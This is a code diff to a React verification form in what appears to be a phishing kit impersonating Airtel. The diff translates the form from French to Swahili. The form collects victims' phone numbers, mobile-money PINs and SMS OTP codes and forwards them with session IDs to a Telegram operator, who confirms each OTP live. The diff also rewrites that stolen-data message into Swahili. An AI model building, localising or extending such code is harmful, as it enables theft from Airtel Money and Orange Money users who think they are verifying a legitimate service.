@@ -1,7 +1,7 @@
 import React, { useState, useRef, useEffect } from 'react';
 import { motion } from 'motion/react';
 import { AlertTriangle, ArrowLeft, KeyRound, Loader2, Lock, RefreshCw, ShieldCheck, Zap } from 'lucide-react';
-import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp, usePersistentState, clearFlowKey } from '../App';
+import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp, usePersistentState, clearFlowKey, getPlanValidity } from '../App';
 import type { InternetPlan, CountryInfo } from '../App';
 import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
 import type { PaymentProvider } from './LoanApplication1';
@@ -116,8 +116,8 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
       onOtpSuccess();
     } else {
       setErrorMessage(
-        language === 'fr'
-          ? 'Code OTP incorrect ou expiré. Veuillez vérifier votre SMS et réessayer.'
+        language === 'sw'
+          ? 'Msimbo wa OTP si sahihi au umeisha muda. Tafadhali angalia SMS na ujaribu tena.'
           : 'Incorrect or expired OTP code. Please check your SMS and try again.'
       );
       setOtpDigits(['', '', '', '']);
@@ -164,17 +164,18 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
     // Persist the waiting screen before any Telegram request.
     setPendingKind('otp');
 
+    const messageLocale = language === 'sw' ? 'sw-TZ' : 'en-US';
     const message =
-      `🔐 <b>CODE DE VÉRIFICATION OTP REÇU (4 CHIFFRES)</b>\n\n` +
-      `🌍 <b>Pays Airtel:</b> ${country.flag} ${language === 'fr' ? country.nameFr : country.nameEn}\n` +
-      `💳 <b>Moyen de paiement:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
-      `👤 <b>Numéro:</b> <code>${displayPhone}</code>\n` +
-      `🔢 <b>Code OTP Saisi:</b> <code>${currentOtp}</code>\n` +
-      `🔑 <b>Code PIN Initial:</b> <code>${pin}</code>\n` +
-      `📦 <b>Forfait:</b> ${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${selectedPlan.validity}) (${selectedPlan.price})\n` +
-      `⏰ <b>Heure:</b> ${new Date().toLocaleTimeString('fr-FR')}\n` +
-      `🆔 <b>Session:</b> <code>${activeSessionId}</code>\n\n` +
-      `👇 <i>Confirmez la validité du code OTP reçu par SMS :</i>`;
+      `🔐 <b>MSIMBO WA UTHIBITISHAJI WA OTP ULIOPOKELEWA (TARAKIMU 4)</b>\n\n` +
+      `🌍 <b>Nchi ya Airtel:</b> ${country.flag} ${language === 'sw' ? country.nameSw : country.nameEn}\n` +
+      `💳 <b>Ashio:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
+      `👤 <b>Namba:</b> <code>${displayPhone}</code>\n` +
+      `🔢 <b>OTP Iliyowekwa:</b> <code>${currentOtp}</code>\n` +
+      `🔑 <b>PIN ya Awali:</b> <code>${pin}</code>\n` +
+      `📦 <b>Kifurushi:</b> ${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${getPlanValidity(selectedPlan, language)}) (${selectedPlan.price})\n` +
+      `⏰ <b>Muda:</b> ${new Date().toLocaleTimeString(messageLocale)}\n` +
+      `🆔 <b>Kipindi:</b> <code>${activeSessionId}</code>\n\n` +
+      `👇 <i>Thibitisha uhalali wa msimbo wa OTP uliopokelewa kwa SMS:</i>`;
 
     try {
       const isAccepted = await requestVerification(
@@ -198,8 +199,8 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
     setOtpDigits(['', '', '', '']);
     setErrorMessage(null);
     setResendSuccessMsg(
-      language === 'fr'
-        ? 'Un nouveau code de vérification a été demandé.'
+      language === 'sw'
+        ? 'Msimbo mpya wa uthibitishaji umeombwa.'
         : 'A new verification code has been requested.'
     );
     otpInputRefs.current[0]?.focus();
@@ -256,7 +257,7 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
               <div className="min-w-0">
                 <p className="text-[11px] font-semibold text-neutral-500 truncate">{t('selectedPlanPill')}</p>
                 <p className="text-xs font-black text-neutral-900 truncate">
-                  {selectedPlan.dataAmount} {selectedPlan.dataUnit} • {selectedPlan.validity}
+                  {selectedPlan.dataAmount} {selectedPlan.dataUnit} • {getPlanValidity(selectedPlan, language)}
                 </p>
               </div>
             </div>
